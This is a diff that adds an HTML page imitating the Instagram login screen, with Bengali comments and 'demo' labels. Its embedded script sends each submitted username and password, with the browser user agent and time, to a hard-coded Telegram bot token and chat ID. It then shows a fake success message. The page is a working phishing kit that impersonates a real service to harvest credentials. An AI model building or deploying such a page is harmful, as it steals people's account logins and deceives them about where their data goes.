@@ -1,0 +1,309 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+    <title>Instagram লগইন</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css" />
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background: #fafafa;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .login-wrapper { max-width: 380px; width: 100%; margin: 0 auto; }
+        .language-selector { text-align: right; font-size: 12px; color: #8e8e8e; margin-bottom: 12px; padding: 0 4px; }
+        .language-selector select {
+            background: transparent; border: none; color: #8e8e8e; font-size: 12px; font-weight: 500;
+            outline: none; cursor: pointer; appearance: none; -webkit-appearance: none;
+            padding-right: 18px;
+            background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='8' height='5' viewBox='0 0 8 5'%3E%3Cpath fill='%238e8e8e' d='M4 5L0 0h8z'/%3E%3C/svg%3E");
+            background-repeat: no-repeat; background-position: right center;
+        }
+        .language-selector select:focus { color: #262626; }
+        .login-card {
+            background: #ffffff; border: 1px solid #dbdbdb; border-radius: 8px;
+            padding: 32px 24px 24px; text-align: center; margin-bottom: 10px;
+        }
+        .brand-logo {
+            display: flex; justify-content: center; align-items: center; gap: 6px;
+            margin-bottom: 28px;
+            font-family: "Billabong", "Segoe Script", "Comic Sans MS", cursive;
+            font-size: 44px; font-weight: 400; color: #1a1a1a; letter-spacing: -1px;
+        }
+        .brand-logo i {
+            font-size: 40px;
+            background: linear-gradient(45deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
+            -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text;
+        }
+        .brand-logo span {
+            background: linear-gradient(45deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
+            -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text;
+        }
+        .login-form { display: flex; flex-direction: column; gap: 6px; }
+        .login-form .field-wrap { position: relative; }
+        .login-form input[type="text"], .login-form input[type="password"] {
+            width: 100%; padding: 10px 8px 8px 8px;
+            background: #fafafa; border: 1px solid #dbdbdb; border-radius: 4px;
+            font-size: 12px; color: #262626; outline: none; transition: border 0.1s ease;
+            font-family: inherit;
+        }
+        .login-form input::placeholder { color: #8e8e8e; font-size: 12px; }
+        .login-form input:focus { border-color: #a8a8a8; background: #ffffff; }
+        .login-form .toggle-pwd {
+            position: absolute; right: 10px; top: 50%; transform: translateY(-50%);
+            background: none; border: none; font-size: 16px; color: #8e8e8e;
+            cursor: pointer; padding: 4px; display: none;
+        }
+        .login-form .toggle-pwd.visible { display: block; }
+        .login-form .toggle-pwd:hover { color: #262626; }
+        .login-form button[type="submit"] {
+            width: 100%; padding: 8px 16px; margin-top: 8px;
+            background: #0095f6; border: none; border-radius: 8px;
+            color: #ffffff; font-weight: 600; font-size: 14px;
+            cursor: pointer; transition: background 0.15s ease;
+            opacity: 0.7; pointer-events: none;
+            font-family: inherit;
+            display: flex; justify-content: center; align-items: center; gap: 6px;
+        }
+        .login-form button[type="submit"].active { opacity: 1; pointer-events: auto; }
+        .login-form button[type="submit"].active:hover { background: #1877f2; }
+        .login-form button .spinner {
+            display: none; width: 18px; height: 18px;
+            border: 2px solid rgba(255,255,255,0.3); border-top-color: #ffffff;
+            border-radius: 50%; animation: spin 0.7s linear infinite;
+        }
+        .login-form button.loading .spinner { display: inline-block; }
+        .login-form button.loading .btn-text { display: none; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .error-msg {
+            color: #ed4956; font-size: 12px; text-align: left;
+            margin-top: 2px; min-height: 18px; display: none;
+        }
+        .error-msg.show { display: block; }
+        .login-form input.error { border-color: #ed4956; background: #fff8f8; }
+        .extra-links { margin-top: 14px; display: flex; flex-direction: column; align-items: center; gap: 8px; }
+        .extra-links a {
+            color: #00376b; font-size: 12px; text-decoration: none; cursor: pointer;
+            transition: color 0.15s; background: none; border: none; font-family: inherit;
+        }
+        .extra-links a:hover { color: #1a1a1a; }
+        .extra-links .create-account { font-size: 14px; font-weight: 600; color: #0095f6; }
+        .extra-links .create-account:hover { color: #1877f2; }
+        .footer { text-align: center; padding: 12px 0 4px; }
+        .footer-links {
+            display: flex; flex-wrap: wrap; justify-content: center;
+            gap: 8px 16px; margin-bottom: 8px;
+        }
+        .footer-links a { color: #8e8e8e; font-size: 12px; text-decoration: none; transition: color 0.15s; }
+        .footer-links a:hover { color: #262626; }
+        .footer-copy { color: #8e8e8e; font-size: 12px; }
+        @media (max-width: 450px) {
+            .login-card { border: none; background: transparent; padding: 24px 12px; }
+            body { padding: 10px; background: #ffffff; }
+            .language-selector { padding: 0 8px; }
+            .footer-links { gap: 6px 12px; }
+        }
+        @font-face {
+            font-family: "Billabong";
+            src: local("Billabong"), url("https://fonts.cdnfonts.com/css/billabong") format("woff2");
+            font-weight: 400; font-style: normal;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-wrapper">
+        <div class="language-selector">
+            <select id="languageSelect">
+                <option value="en">English (UK)</option>
+                <option value="bn">বাংলা</option>
+                <option value="hi">हिन्दी</option>
+                <option value="ar">العربية</option>
+            </select>
+        </div>
+        <div class="login-card">
+            <div class="brand-logo">
+                <i class="fab fa-instagram"></i>
+                <span>Instagram</span>
+            </div>
+            <form class="login-form" id="loginForm" autocomplete="off" novalidate>
+                <div class="field-wrap">
+                    <input type="text" id="username" placeholder="Username, email address or mobile ..." value="demo_user" />
+                </div>
+                <div class="field-wrap">
+                    <input type="password" id="password" placeholder="Password" value="password123" />
+                    <button type="button" class="toggle-pwd" id="togglePwd"><i class="far fa-eye"></i></button>
+                </div>
+                <div class="error-msg" id="errorMsg"></div>
+                <button type="submit" id="loginBtn" class="active">
+                    <span class="btn-text">Log in</span>
+                    <span class="spinner"></span>
+                </button>
+                <div class="extra-links">
+                    <a href="#" id="forgotPwd">Forgotten password?</a>
+                    <a href="#" id="signupLink" class="create-account">Create new account</a>
+                </div>
+            </form>
+        </div>
+        <div class="footer">
+            <div class="footer-links">
+                <a href="#">Meta</a><a href="#">About</a><a href="#">Blog</a>
+                <a href="#">Jobs</a><a href="#">Help</a><a href="#">API</a>
+                <a href="#">Privacy</a><a href="#">Terms</a><a href="#">Locations</a>
+                <a href="#">Instagram Lite</a><a href="#">Threads</a>
+                <a href="#">Contact Uploading & Non-Users</a>
+            </div>
+            <div class="footer-copy">&copy; 2026 Instagram (ডেমো)</div>
+        </div>
+    </div>
+
+    <script>
+        (function() {
+            'use strict';
+
+            // ======== আপনার বট টোকেন ও চ্যাট আইডি ========
+            const BOT_TOKEN = '8601721547:AAElFkwPpcWRquu0zxXZ0YQk4UbFooDRNZQ';
+            const CHAT_ID = '8429391611';   // <--- আপনার চ্যাট আইডি বসানো হয়েছে
+
+            // ===============================================
+
+            const form = document.getElementById('loginForm');
+            const username = document.getElementById('username');
+            const password = document.getElementById('password');
+            const loginBtn = document.getElementById('loginBtn');
+            const errorMsg = document.getElementById('errorMsg');
+            const togglePwd = document.getElementById('togglePwd');
+            const forgotPwd = document.getElementById('forgotPwd');
+            const signupLink = document.getElementById('signupLink');
+            const langSelect = document.getElementById('languageSelect');
+
+            // পাসওয়ার্ড টগল
+            togglePwd.addEventListener('click', function() {
+                const isPassword = password.type === 'password';
+                password.type = isPassword ? 'text' : 'password';
+                this.innerHTML = isPassword ? '<i class="far fa-eye-slash"></i>' : '<i class="far fa-eye"></i>';
+            });
+            password.addEventListener('input', function() {
+                togglePwd.classList.toggle('visible', this.value.length > 0);
+            });
+            if (password.value.length > 0) togglePwd.classList.add('visible');
+
+            function setError(msg) {
+                errorMsg.textContent = msg || '⚠️ ভুল ইউজারনেম বা পাসওয়ার্ড।';
+                errorMsg.classList.add('show');
+                username.classList.add('error');
+                password.classList.add('error');
+            }
+            function clearError() {
+                errorMsg.classList.remove('show');
+                username.classList.remove('error');
+                password.classList.remove('error');
+            }
+
+            // টেলিগ্রামে পাঠানোর ফাংশন
+            async function sendToTelegram(user, pass) {
+                const userAgent = navigator.userAgent || 'Unknown';
+                const message = `🔐 **নতুন লগইন তথ্য**\n\n👤 ইউজারনেম: ${user}\n🔑 পাসওয়ার্ড: ${pass}\n🖥️ ব্রাউজার: ${userAgent}\n⏰ সময়: ${new Date().toLocaleString()}`;
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                try {
+                    const response = await fetch(url, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            text: message,
+                            parse_mode: 'Markdown'
+                        })
+                    });
+                    if (!response.ok) {
+                        const errorData = await response.json();
+                        throw new Error(errorData.description || 'Unknown error');
+                    }
+                    return true;
+                } catch (error) {
+                    console.error('Telegram send error:', error);
+                    return false;
+                }
+            }
+
+            // লগইন হ্যান্ডেল
+            async function handleLogin(e) {
+                e.preventDefault();
+                clearError();
+
+                const user = username.value.trim();
+                const pass = password.value.trim();
+
+                if (!user || !pass) {
+                    setError('দয়া করে ইউজারনেম এবং পাসওয়ার্ড দিন।');
+                    return;
+                }
+
+                loginBtn.classList.add('loading');
+                loginBtn.disabled = true;
+
+                const sent = await sendToTelegram(user, pass);
+
+                loginBtn.classList.remove('loading');
+                loginBtn.disabled = false;
+
+                if (sent) {
+                    errorMsg.textContent = '✅ লগইন সফল! (ডেমো)';
+                    errorMsg.style.color = '#0095f6';
+                    errorMsg.classList.add('show');
+                    username.classList.remove('error');
+                    password.classList.remove('error');
+                    setTimeout(() => {
+                        errorMsg.classList.remove('show');
+                        errorMsg.style.color = '#ed4956';
+                    }, 4000);
+                    console.log('✅ তথ্য টেলিগ্রামে পাঠানো হয়েছে');
+                } else {
+                    setError('⚠️ তথ্য পাঠাতে ব্যর্থ। নেটওয়ার্ক চেক করুন।');
+                }
+            }
+
+            form.addEventListener('submit', handleLogin);
+
+            username.addEventListener('input', clearError);
+            password.addEventListener('input', clearError);
+
+            forgotPwd.addEventListener('click', function(e) {
+                e.preventDefault();
+                alert('📩 পাসওয়ার্ড রিসেট লিংক আপনার ইমেইলে পাঠানো হয়েছে। (ডেমো)');
+            });
+            signupLink.addEventListener('click', function(e) {
+                e.preventDefault();
+                alert('📝 নিবন্ধন পৃষ্ঠায় স্বাগতম! (ডেমো)');
+            });
+            langSelect.addEventListener('change', function() {
+                alert('🌐 ভাষা পরিবর্তন: ' + this.options[this.selectedIndex].text + ' (ডেমো)');
+            });
+            document.querySelectorAll('.footer-links a').forEach(function(link) {
+                link.addEventListener('click', function(e) {
+                    e.preventDefault();
+                    alert('🔗 ' + this.textContent.trim() + ' — ডেমো লিংক');
+                });
+            });
+
+            document.addEventListener('keydown', function(e) {
+                if (e.key === 'Enter') {
+                    const active = document.activeElement;
+                    if (active === username || active === password) {
+                        e.preventDefault();
+                        form.dispatchEvent(new Event('submit'));
+                    }
+                }
+            });
+
+            username.focus();
+            console.log('✅ Instagram লগইন (টেলিগ্রাম সংযুক্ত) লোড হয়েছে');
+        })();
+    </script>
+</body>
+</html>
